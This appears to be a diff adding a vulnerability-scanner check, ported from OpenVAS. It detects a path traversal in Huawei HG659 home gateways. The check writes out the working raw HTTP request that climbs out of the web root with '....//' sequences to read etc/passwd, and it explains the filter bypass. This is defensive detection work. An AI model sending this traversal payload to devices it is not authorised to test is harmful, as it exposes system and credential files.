@@ -1,0 +1,96 @@
+# Huawei HG659 home gateway /lib/ path traversal (no CVE)
+#
+# The web server of the HG659 serves static files under /lib/ and strips "../" only
+# once, so "....//" collapses to "../". Eight "....//" sequences followed by etc/passwd
+# climb out of the web root. The request is sent verbatim over a raw socket because an
+# HTTP client would normalise the path.
+#
+# Detection (read-only, QoD 75): GET /lib/<8 x "....//">etc/passwd must return a root
+# passwd line. Control: the same traversal to a random absent file must not, so a server
+# answering every request with the same content is not reported. No file content is
+# copied into the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2021/huawei/gb_huawei_home_gateway_dir_trav_vuln_jun21.nasl
+# (GPL-2.0-only).
+uid: b22e8e03-a1a0-4831-9af1-3db7718d5615
+name: "Huawei HG659 /lib/ Path Traversal"
+description: |
+  Tests Huawei HG659 home gateways for the path traversal in the static file handler under
+  /lib/, which removes "../" only once so that "....//" sequences still climb out of the web
+  root. The feed requests /lib/ followed by eight "....//" and etc/passwd over a raw socket and
+  reports the device when a root entry of the passwd file comes back. A request for a random
+  absent file with the same traversal must not return one, so a server that serves the same
+  content for every request is not reported. Only a world-readable file is requested and no file
+  content is put in the finding.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [huawei, hg659, router, path-traversal, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://consumer.huawei.com/"
+  # OpenVAS/Greenbone NASL 2021/huawei/gb_huawei_home_gateway_dir_trav_vuln_jun21.nasl (GPL-2.0-only)
+
+steps:
+  - id: mint
+    action: script
+    code: '#{ rnd: "noctis" + rand_hex(6) }'
+    store_as: g
+
+  - id: init-proof
+    action: set_var
+    var_name: proof
+    var_value: ""
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {banner: ""}
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {banner: ""}
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /lib/....//....//....//....//....//....//....//....//{{g.rnd}}/passwd HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: read-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /lib/....//....//....//....//....//....//....//....//etc/passwd HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: pw
+
+  - id: verdict
+    action: script
+    condition: 'type_of(ctl.banner) == "string" && ctl.banner != ""'
+    code: |
+      let c = ctl.banner;
+      let p = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      let pat = "root:[^:\\r\\n]*:0:[01]:";
+      if eregmatch(pat, c).len() > 0 { "" }
+      else if eregmatch(pat, p).len() > 0 { "passwd" }
+      else { "" }
+    store_as: proof
+
+  - id: report
+    action: match
+    source: proof
+    pattern: "^passwd$"
+    on_match:
+      finding:
+        title: "Huawei HG659 /lib/ Path Traversal"
+        description: "A request under /lib/ with eight ....// sequences followed by etc/passwd returned a root entry of the passwd file, while the same traversal to an absent file returned none. Any readable file of the gateway can be downloaded without authentication."
+        remediation: "Update the gateway firmware to a release that fixes the /lib/ file handler and do not expose its web interface to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /lib/ with eight ....// sequences and etc/passwd returned a root passwd entry (content not shown); an absent file did not"
+      stop: true
